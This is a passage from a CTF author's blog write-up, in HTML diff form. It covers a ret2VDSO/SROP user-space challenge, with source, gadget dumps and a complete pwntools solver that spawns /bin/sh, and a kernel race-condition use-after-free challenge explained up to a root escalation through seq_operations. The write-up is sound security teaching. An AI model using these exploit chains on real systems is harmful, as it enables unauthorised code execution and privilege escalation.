+</span><span class="n">edit_movie</span><span class="p">(</span><span class="mi">12</span><span class="p">,</span><span class="n">asm</span><span class="p">(</span><span class="s">"nop"</span><span class="p">)</span><span class="o">*</span><span class="mh">0x300</span><span class="o">+</span><span class="n">shellcode</span><span class="p">)</span>
+</code></pre></div></div>
+
+<hr />
+
+<h1 id="ret2tunisia">ret2Tunisia</h1>
+
+<p>the challenge name is ret2Tunisia , but it’s close to ret2VDSO challenge , the challenge makes use of the VDSO memory region , which is a kernel specific region (not affected even by docker) . Thats why i provided a qemu setup , to make things more reliable . I also hinted on some debug stuff to help them get started faster.</p>
+
+<h3 id="source-code-">source code :</h3>
+
+<div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kt">void</span> <span class="nf">main</span><span class="p">(){</span>
+
+    <span class="n">setup</span><span class="p">();</span>
+    <span class="kt">char</span> <span class="n">input</span><span class="p">[</span><span class="mh">0x30</span><span class="p">];</span>
+    <span class="n">printf</span><span class="p">(</span><span class="s">"most useful leak ever %p</span><span class="se">\n</span><span class="s">"</span><span class="p">,</span> <span class="o">&amp;</span><span class="n">input</span><span class="p">);</span>
+
+    <span class="n">close</span><span class="p">(</span><span class="mi">1</span><span class="p">);</span>
+
+    <span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span> <span class="n">input</span><span class="p">,</span> <span class="mh">0x200</span><span class="p">);</span>
+
+    <span class="k">return</span> <span class="mi">1</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div></div>
+
+<h3 id="tldr-">tldr :</h3>
+
+<ul>
+  <li>no useful gadgets , stdout is closed so restarting and getting some memory leak is useless .</li>
+  <li>Other than the stack leak , we have absolutely nothing , no PIE leak , no libc or any other stuff .</li>
+</ul>
+
+<p>executing this binary on our machine (outside qemu)
+we get this kind of mapping</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>0x00007ffc3c5c8000 0x00007ffc3c5ea000 0x0000000000022000 0x0000000000000000 rw- <span class="o">[</span>stack]  &lt;-  <span class="nv">$rbx</span>, <span class="nv">$rsp</span>, <span class="nv">$rbp</span>, <span class="nv">$rsi</span>
+0x00007ffc3c5f5000 0x00007ffc3c5f9000 0x0000000000004000 0x0000000000000000 r-- <span class="o">[</span>vvar]
+0x00007ffc3c5f9000 0x00007ffc3c5fb000 0x0000000000002000 0x0000000000000000 r-x <span class="o">[</span>vdso]
+gef&gt; p 0x00007ffc3c5f5000-0x00007ffc3c5ea000
+<span class="nv">$1</span> <span class="o">=</span> 0xb000
+</code></pre></div></div>
+
+<p>we can see that there is a region called <code class="language-plaintext highlighter-rouge">VDSO</code> that has <code class="language-plaintext highlighter-rouge">r-x</code> which is close to stack (offset between them is maybe 12 bits bruteforceable at worst case) . So yeah lets look up this region from inside the qemu setup .</p>
+
+<p><img src="/assets/posts/finals26/qemu-gdb.png" alt="gdb" /></p>
+
+<p>So VDSO is at constant offset from stack , not even brute force is needed .</p>
+
+<p>lets dump that 0x1000 memory region and see what gadgets does it contain .</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code> pwn1 file vdso
+vdso: ELF 64-bit LSB shared object, x86-64, version 1 <span class="o">(</span>SYSV<span class="o">)</span>, dynamically linked, stripped
+➜  pwn1 ROPgadget
+➜  pwn1 ROPgadget <span class="nt">--binary</span> vdso <span class="o">&gt;</span> gadgets                                                                      ➜  pwn1 <span class="nb">cat </span>gadgets | <span class="nb">grep </span>pop
+➜  pwn1 <span class="nb">cat </span>gadgets
+Gadgets information
+...
+0x0000733f2cf69554 : mov eax, 0x60 <span class="p">;</span> syscall
+0x0000733f2cf6955c : mov eax, 0xc9 <span class="p">;</span> syscall
+0x0000733f2cf69544 : mov eax, 0xe4 <span class="p">;</span> syscall
+0x0000733f2cf6954c : mov eax, 0xe5 <span class="p">;</span> syscall
+...
+0x0000733f2cf69549 : syscall
+...
+0x0000733f2cf6957e : xor eax, eax <span class="p">;</span> ret
+</code></pre></div></div>
+
+<h3 id="exploitation-1">exploitation</h3>
+<ul>
+  <li>we have a <code class="language-plaintext highlighter-rouge">syscall</code> gadget , and a <code class="language-plaintext highlighter-rouge">xor eax, eax</code> gadget , along side a useless <code class="language-plaintext highlighter-rouge">mov eax, 0x60 ; syscall</code> gadget</li>
+  <li>
+    <p>one easy way to get full control here is to go for a <code class="language-plaintext highlighter-rouge">sigreturn</code> syscall , but that would require <code class="language-plaintext highlighter-rouge">rax==0xf</code> which isnt available to us , so we’ll have to look for way to do that</p>
+  </li>
+  <li>looking at the registers right when we are returning from main , this is the state of our registers</li>
+</ul>
+
+<p><img src="/assets/posts/finals26/registers.png" alt="gdb" /></p>
+
+<p>looking at the state of those registers , they look very suitable for a <code class="language-plaintext highlighter-rouge">read</code> syscall , if we could do this , we can feed <code class="language-plaintext highlighter-rouge">0xf</code> into the read and we’ll have <code class="language-plaintext highlighter-rouge">rax==0xf</code> as a return value , after which we can directly call <code class="language-plaintext highlighter-rouge">syscall</code> and get a SROP attack . If only we had <code class="language-plaintext highlighter-rouge">$rax==0</code></p>
+
+<p>well thats what the gadget <code class="language-plaintext highlighter-rouge">0x0000733f2cf6957e : xor eax, eax ; ret</code> is for xd luckily for us</p>
+
+<ul>
+  <li>after that the SROP payload is just trivial , just make sure to setup the <code class="language-plaintext highlighter-rouge">flags</code> registers as qemu might crash if they are incorrect</li>
+</ul>
+
+<h3 id="solver">solver</h3>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">p</span><span class="p">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="s">"most useful leak ever "</span><span class="p">)</span>
+<span class="n">leak</span><span class="o">=</span><span class="nb">int</span><span class="p">(</span><span class="n">p</span><span class="p">.</span><span class="n">recvline</span><span class="p">().</span><span class="n">strip</span><span class="p">(),</span><span class="mi">16</span><span class="p">)</span>
+<span class="n">log</span><span class="p">.</span><span class="n">info</span><span class="p">(</span><span class="s">"leak: "</span><span class="o">+</span><span class="nb">hex</span><span class="p">(</span><span class="n">leak</span><span class="p">))</span>
+<span class="c1">#vdso=leak+0x1740-0x30
+</span><span class="n">vdso</span><span class="o">=</span><span class="n">leak</span><span class="o">+</span><span class="mh">0x450</span><span class="o">-</span><span class="mh">0x10</span>
+
+<span class="n">log</span><span class="p">.</span><span class="n">info</span><span class="p">(</span><span class="s">"vdso: "</span><span class="o">+</span><span class="nb">hex</span><span class="p">(</span><span class="n">vdso</span><span class="p">))</span>
+
+<span class="n">xor_rax</span><span class="o">=</span><span class="n">vdso</span><span class="o">+</span><span class="mh">0x57e</span>
+<span class="n">syscall</span><span class="o">=</span><span class="n">vdso</span><span class="o">+</span><span class="mh">0x549</span>
+
+<span class="n">ropchain</span><span class="o">=</span><span class="sa">b</span><span class="s">"A"</span><span class="o">*</span><span class="mh">0x30</span>
+<span class="n">ropchain</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+<span class="n">ropchain</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="n">xor_rax</span><span class="p">)</span>
+<span class="n">ropchain</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="n">syscall</span><span class="p">)</span> <span class="c1"># executes read syscall to control rax , then read 0xf for sigret syscall
+</span><span class="n">ropchain</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="n">syscall</span><span class="p">)</span> <span class="c1"># sigretsyscall
+</span>
+<span class="n">binsh</span><span class="o">=</span><span class="n">leak</span> <span class="c1">#for now
+</span>
+<span class="n">frame</span> <span class="o">=</span> <span class="n">SigreturnFrame</span><span class="p">()</span>
+<span class="n">frame</span><span class="p">.</span><span class="n">rax</span><span class="o">=</span><span class="mh">0x3b</span>
+<span class="n">frame</span><span class="p">.</span><span class="n">rdi</span><span class="o">=</span><span class="n">binsh</span>
+<span class="n">frame</span><span class="p">.</span><span class="n">rsi</span><span class="o">=</span><span class="mi">0</span>
+<span class="n">frame</span><span class="p">.</span><span class="n">rdx</span><span class="o">=</span><span class="mi">0</span>
+<span class="n">frame</span><span class="p">.</span><span class="n">r15</span><span class="o">=</span><span class="n">u64</span><span class="p">(</span><span class="s">"/bin/sh</span><span class="se">\x00</span><span class="s">"</span><span class="p">)</span>
+<span class="n">frame</span><span class="p">.</span><span class="n">rsp</span><span class="o">=</span><span class="n">binsh</span><span class="o">-</span><span class="mh">0x100</span>
+<span class="n">frame</span><span class="p">.</span><span class="n">csgsfs</span> <span class="o">=</span> <span class="mh">0x002b000000000033</span>
+<span class="n">frame</span><span class="p">.</span><span class="n">rip</span><span class="o">=</span><span class="n">syscall</span>
+<span class="c1"># $cs: 0x0033 $ss: 0x002b $ds: 0x0000 $es: 0x0000 $fs: 0x0000 $gs: 0x0000
+</span>
+<span class="c1">#frame.rip=0x1122334455
+</span>
+<span class="n">ropchain</span><span class="o">+=</span><span class="nb">bytes</span><span class="p">(</span><span class="n">frame</span><span class="p">)[:</span><span class="mh">0xe8</span><span class="p">]</span>
+<span class="n">p</span><span class="p">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">ropchain</span><span class="p">)</span>
+
+<span class="n">pause</span><span class="p">()</span>
+<span class="n">p</span><span class="p">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s">"/bin/sh</span><span class="se">\x00</span><span class="s">"</span><span class="p">.</span><span class="n">ljust</span><span class="p">(</span><span class="mh">0xf</span><span class="o">-</span><span class="mi">1</span><span class="p">,</span><span class="sa">b</span><span class="s">"a"</span><span class="p">))</span>
+</code></pre></div></div>
+
+<hr />
+
+<h1 id="your-favorite-benchmark">Your favorite benchmark</h1>
+
+<h3 id="tldr">tldr</h3>
+
+<p>kernel chall with a race condtion leading to UAF write on <code class="language-plaintext highlighter-rouge">kmem_cache</code> slabs (chosen size too) , KASLR + SMEP + SMAP disabled . Userfaultd is also accessible from userland without priviliged namespaces .</p>
+
+<h3 id="source-1">source</h3>
+
+<div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">static</span> <span class="kt">long</span> <span class="nf">pwn_ioctl</span><span class="p">(</span><span class="k">struct</span> <span class="n">file</span> <span class="o">*</span><span class="n">file</span><span class="p">,</span> <span class="kt">unsigned</span> <span class="kt">int</span> <span class="n">cmd</span><span class="p">,</span> <span class="kt">unsigned</span> <span class="kt">long</span> <span class="n">arg</span><span class="p">)</span>
+<span class="p">{</span>
+    <span class="k">struct</span> <span class="n">user_req</span> <span class="n">req</span><span class="p">;</span>
+    <span class="kt">long</span> <span class="n">ret</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span>
+
+    <span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="n">file</span><span class="p">;</span>
+
+    <span class="k">if</span> <span class="p">(</span><span class="n">copy_from_user</span><span class="p">(</span><span class="o">&amp;</span><span class="n">req</span><span class="p">,</span> <span class="p">(</span><span class="kt">void</span> <span class="n">__user</span> <span class="o">*</span><span class="p">)</span><span class="n">arg</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">req</span><span class="p">)))</span>
+        <span class="k">return</span> <span class="o">-</span><span class="mi">1</span><span class="p">;</span>
+
+    <span class="k">switch</span> <span class="p">(</span><span class="n">cmd</span><span class="p">)</span>
+    <span class="p">{</span>
+    <span class="k">case</span> <span class="n">PWN_IOCTL_ALLOC</span><span class="p">:</span>
+        <span class="n">mutex_lock</span><span class="p">(</span><span class="o">&amp;</span><span class="n">pwn_lock</span><span class="p">);</span>
+        <span class="k">if</span> <span class="p">(</span><span class="n">obj</span> <span class="o">||</span> <span class="n">req</span><span class="p">.</span><span class="n">size</span> <span class="o">==</span> <span class="mi">0</span> <span class="o">||</span> <span class="n">req</span><span class="p">.</span><span class="n">size</span> <span class="o">&gt;</span> <span class="n">PWN_MAX_SIZE</span><span class="p">)</span>
+        <span class="p">{</span>
+            <span class="n">ret</span> <span class="o">=</span> <span class="o">-</span><span class="mi">1</span><span class="p">;</span>
+            <span class="n">mutex_unlock</span><span class="p">(</span><span class="o">&amp;</span><span class="n">pwn_lock</span><span class="p">);</span>
+            <span class="k">break</span><span class="p">;</span>
+        <span class="p">}</span>
+        <span class="n">obj</span> <span class="o">=</span> <span class="n">kmalloc</span><span class="p">(</span><span class="n">req</span><span class="p">.</span><span class="n">size</span><span class="p">,</span> <span class="n">GFP_KERNEL</span><span class="p">);</span>
+        <span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="n">obj</span><span class="p">)</span>
+        <span class="p">{</span>
+            <span class="n">ret</span> <span class="o">=</span> <span class="o">-</span><span class="mi">1</span><span class="p">;</span>
+            <span class="n">mutex_unlock</span><span class="p">(</span><span class="o">&amp;</span><span class="n">pwn_lock</span><span class="p">);</span>
+            <span class="k">break</span><span class="p">;</span>
+        <span class="p">}</span>
+        <span class="n">obj_size</span> <span class="o">=</span> <span class="n">req</span><span class="p">.</span><span class="n">size</span><span class="p">;</span>
+        <span class="n">pr_info</span><span class="p">(</span><span class="s">"pwn: allocated object size %u</span><span class="se">\n</span><span class="s">"</span><span class="p">,</span> <span class="n">req</span><span class="p">.</span><span class="n">size</span><span class="p">);</span>
+        <span class="n">mutex_unlock</span><span class="p">(</span><span class="o">&amp;</span><span class="n">pwn_lock</span><span class="p">);</span>
+        <span class="k">break</span><span class="p">;</span>
+
+    <span class="k">case</span> <span class="n">PWN_IOCTL_FREE</span><span class="p">:</span>
+        <span class="n">mutex_lock</span><span class="p">(</span><span class="o">&amp;</span><span class="n">pwn_lock</span><span class="p">);</span>
+        <span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="n">obj</span><span class="p">)</span>
+        <span class="p">{</span>
+            <span class="n">ret</span> <span class="o">=</span> <span class="o">-</span><span class="mi">1</span><span class="p">;</span>
+            <span class="n">mutex_unlock</span><span class="p">(</span><span class="o">&amp;</span><span class="n">pwn_lock</span><span class="p">);</span>
+            <span class="k">break</span><span class="p">;</span>
+        <span class="p">}</span>
+
+        <span class="n">kfree</span><span class="p">(</span><span class="n">obj</span><span class="p">);</span>
+        <span class="n">mutex_unlock</span><span class="p">(</span><span class="o">&amp;</span><span class="n">pwn_lock</span><span class="p">);</span>
+
+        <span class="k">if</span> <span class="p">(</span><span class="n">put_user</span><span class="p">(</span><span class="mi">0UL</span><span class="p">,</span> <span class="p">(</span><span class="kt">unsigned</span> <span class="kt">long</span> <span class="n">__user</span> <span class="o">*</span><span class="p">)</span><span class="n">req</span><span class="p">.</span><span class="n">ret_ptr</span><span class="p">))</span>
+            <span class="n">ret</span> <span class="o">=</span> <span class="o">-</span><span class="mi">1</span><span class="p">;</span>
+
+        <span class="n">obj</span> <span class="o">=</span> <span class="nb">NULL</span><span class="p">;</span>
+        <span class="n">obj_size</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span>
+        <span class="n">pr_info</span><span class="p">(</span><span class="s">"pwn: freed object</span><span class="se">\n</span><span class="s">"</span><span class="p">);</span>
+        <span class="k">break</span><span class="p">;</span>
+
+    <span class="k">case</span> <span class="n">PWN_IOCTL_WRITE</span><span class="p">:</span>
+        <span class="n">mutex_lock</span><span class="p">(</span><span class="o">&amp;</span><span class="n">pwn_lock</span><span class="p">);</span>
+        <span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="n">obj</span> <span class="o">||</span> <span class="n">req</span><span class="p">.</span><span class="n">size</span> <span class="o">==</span> <span class="mi">0</span> <span class="o">||</span> <span class="n">req</span><span class="p">.</span><span class="n">size</span> <span class="o">&gt;</span> <span class="n">obj_size</span><span class="p">)</span>
+        <span class="p">{</span>
+            <span class="n">ret</span> <span class="o">=</span> <span class="o">-</span><span class="mi">1</span><span class="p">;</span>
+            <span class="n">mutex_unlock</span><span class="p">(</span><span class="o">&amp;</span><span class="n">pwn_lock</span><span class="p">);</span>
+            <span class="k">break</span><span class="p">;</span>
+        <span class="p">}</span>
+        <span class="k">if</span> <span class="p">(</span><span class="n">copy_from_user</span><span class="p">(</span><span class="n">obj</span><span class="p">,</span> <span class="p">(</span><span class="kt">void</span> <span class="n">__user</span> <span class="o">*</span><span class="p">)</span><span class="n">req</span><span class="p">.</span><span class="n">buf</span><span class="p">,</span> <span class="n">req</span><span class="p">.</span><span class="n">size</span><span class="p">))</span>
+            <span class="n">ret</span> <span class="o">=</span> <span class="o">-</span><span class="mi">1</span><span class="p">;</span>
+        <span class="n">pr_info</span><span class="p">(</span><span class="s">"pwn: wrote %u bytes</span><span class="se">\n</span><span class="s">"</span><span class="p">,</span> <span class="n">req</span><span class="p">.</span><span class="n">size</span><span class="p">);</span>
+        <span class="n">mutex_unlock</span><span class="p">(</span><span class="o">&amp;</span><span class="n">pwn_lock</span><span class="p">);</span>
+        <span class="k">break</span><span class="p">;</span>
+
+    <span class="nl">default:</span>
+        <span class="n">ret</span> <span class="o">=</span> <span class="o">-</span><span class="mi">1</span><span class="p">;</span>
+        <span class="k">break</span><span class="p">;</span>
+    <span class="p">}</span>
+
+    <span class="k">return</span> <span class="n">ret</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div></div>
+
+<h3 id="bug">bug</h3>
+
+<ul>
+  <li>in <code class="language-plaintext highlighter-rouge">PWN_IOCTL_FREE</code> , the lock is released before nulling the pointer , so we can race a <code class="language-plaintext highlighter-rouge">PWN_IOCTL_WRITE</code> to get a write on that freed pointer before it gets nulled</li>
+  <li>although its possible , and the time windows (although being small) is quite decent for exploitation , we can use the <code class="language-plaintext highlighter-rouge">userfaultfd</code> technique , you can refer to my <a href="https://blog.buddurid.tech/ndays/2026-04-10-cve-2020-27786">article</a> to get a brief explanation of userfaultd and it’s usage</li>
+  <li>while the pointer is free and still dangling , we can reallocate it into another object (no need for spraying , only one decisive allocation is enough) that gets allocated from the same size and from the <code class="language-plaintext highlighter-rouge">kmem_cache</code> slab</li>
+  <li>looking up this ‘would absolutely recommend’ <a href="https://ptr-yudai.hatenablog.com/entry/2020/03/16/165628">blogpost</a> by ptr yudai , we can choose one easy object like <code class="language-plaintext highlighter-rouge">seq_operations</code> , which is allocated just by <code class="language-plaintext highlighter-rouge">open("/proc/self/stat")</code></li>
+  <li><code class="language-plaintext highlighter-rouge">seq_operations</code> is a struct of 4 function pointers , the <code class="language-plaintext highlighter-rouge">start</code> member is executed when you read from that file , so just overwrite the pointer with a <code class="language-plaintext highlighter-rouge">commit_creds(init_task.cred)</code> , or simply traverse the tasks linked-list until we find our process task , then just overwrite the uid and gid members to 0 (root)</li>
+</ul>
+
+<h3 id="exploit-1">exploit</h3>
+
+<p>I’ll leave it to the reader (or their slopper) to make their own exploit .</p>
+
+<hr />
+
+<p>If you stuck this long , congrats your brain is not fully fried . Hope you learned a thing or 2 from this poorly made writeup . Also feel free to DM me for any question or convo you want . Sayonnara 👋👋</p>
+
+</article>
+
+            </main><footer>
+    <div class="window-container">
+        <div class="window">
+            <div class="contacts">
+                <p><a href="https://github.com/buddurid">Github</a></p>
+                <p><a href="mailto:bbahae624@gmail.com">Email</a></p>
+                <p><a href="https://x.com/buddurid">Twitter</a></p>
+                <p><a href="https://www.linkedin.com/in/bahae-bahrini/">LinkedIn</a></p>
+                <p><a href="">Discord:#buddurid</a></p>
+                <p><a href="">CTFTime</a></p>
+            </div>
+            <p>©2024    Buddurid</p>
+        </div>
+    </div>
+    <script src="/assets/footer-fix.js"></script>
+</footer>
+</div>
+    </body>
+</html>
